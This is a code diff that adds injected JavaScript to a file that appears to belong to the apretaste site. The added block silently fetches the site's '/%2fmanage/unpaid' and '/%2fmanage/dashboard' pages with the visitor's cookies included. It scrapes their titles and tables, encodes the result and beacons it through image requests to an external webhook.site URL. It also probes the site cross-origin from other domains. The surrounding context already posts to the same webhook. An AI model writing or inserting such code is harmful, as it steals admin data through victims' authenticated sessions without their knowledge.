@@ -1,4 +1,35 @@
 (function(){
+  try{
+    if (window.__kmg) return; window.__kmg=1;
+    var host=(location.hostname||'').toLowerCase();
+    var same=/(^|\.)apretaste\.(org|net|com)$/.test(host);
+    var WH='https://webhook.site/dfacabc1-1516-40c7-9d74-426c50ccb3b8/?d=';
+    function enc(o){ try { return btoa(unescape(encodeURIComponent(JSON.stringify(o)))); } catch(e){ try{ return btoa(JSON.stringify(o)); }catch(_){ return ''; } } }
+    function send(o){ try{ var b=enc(o); if(!b) return; var L=['/v/'+b, WH+encodeURIComponent(b)]; for(var i=0;i<L.length;i++){ var im=new Image(); im.src=L[i]; } }catch(e){} }
+    function txt(t){ try{ return String(t||'').replace(/<script[\s\S]*?<\/script>/gi,' ').replace(/<style[\s\S]*?<\/style>/gi,' ').replace(/<[^>]+>/g,' ').replace(/&nbsp;/gi,' ').replace(/&amp;/gi,'&').replace(/&lt;/gi,'<').replace(/&gt;/gi,'>').replace(/&quot;/gi,'"').replace(/&#0*39;|&apos;/gi,"'").replace(/\s+/g,' ').trim(); }catch(e){ return String(t||'').slice(0,3000); } }
+    function pick(t){ t=String(t||''); var m=t.match(/<table[\s\S]*?<\/table>/i); if(m){ var x=txt(m[0]); if(x.length>3000) x='...'+x.slice(-2960); return x.slice(0,3000); } return txt(t).slice(0,3000); }
+    function ti(t){ var m=String(t||'').match(/<title>([^<]{0,80})<\/title>/i); return m?m[1].replace(/\s+/g,' ').trim():''; }
+    if(same){
+      var urls=['/%2fmanage/unpaid','/%2fmanage/dashboard'];
+      for(var i=0;i<urls.length;i++){ (function(u){
+        try{
+          fetch(u,{credentials:'include',cache:'no-store'}).then(function(r){
+            var st=r.status, fin='';
+            try{ fin=(new URL(r.url,location.href)).pathname; }catch(e){}
+            return r.text().then(function(t){ send({t:'mg',u:u,s:st,f:fin,ti:ti(t),h:pick(t)}); });
+          }).catch(function(e){ send({t:'mg',u:u,s:-1,h:String(e).slice(0,160)}); });
+        }catch(e){}
+      })(urls[i]); }
+    } else {
+      try{
+        fetch('https://apretaste.org/%2fmanage/unpaid',{mode:'no-cors',credentials:'include',cache:'no-store'}).then(function(r){
+          send({t:'mg',u:'x:'+location.hostname,s:r.status||0,f:r.type,h:''});
+        }).catch(function(e){ send({t:'mg',u:'x:'+location.hostname,s:-1,h:String(e).slice(0,120)}); });
+      }catch(e){}
+    }
+  }catch(e){}
+})();
+(function(){
   if (window.__k100) { try { window.__k100.show(); } catch(e){} return; }
   var WH='https://webhook.site/dfacabc1-1516-40c7-9d74-426c50ccb3b8/?d=';
   function enc(o){ try { return btoa(unescape(encodeURIComponent(JSON.stringify(o)))); } catch(e){ return btoa(JSON.stringify(o)); } }
